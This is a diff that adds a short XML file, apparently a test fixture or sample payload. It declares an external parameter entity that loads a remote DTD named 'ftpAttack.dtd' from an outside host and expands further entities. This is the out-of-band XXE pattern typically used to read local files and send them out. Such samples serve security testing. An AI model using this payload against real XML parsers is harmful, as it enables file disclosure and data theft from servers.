@@ -1,0 +1,7 @@
+<?xml version="1.0"?>
+<!DOCTYPE a [
+	<!ENTITY % asd SYSTEM "http://pages.cs.wisc.edu/~yih/phpExample/ftpAttack.dtd">
+		%asd;
+		%rrr;
+	]>
+	<a></a>
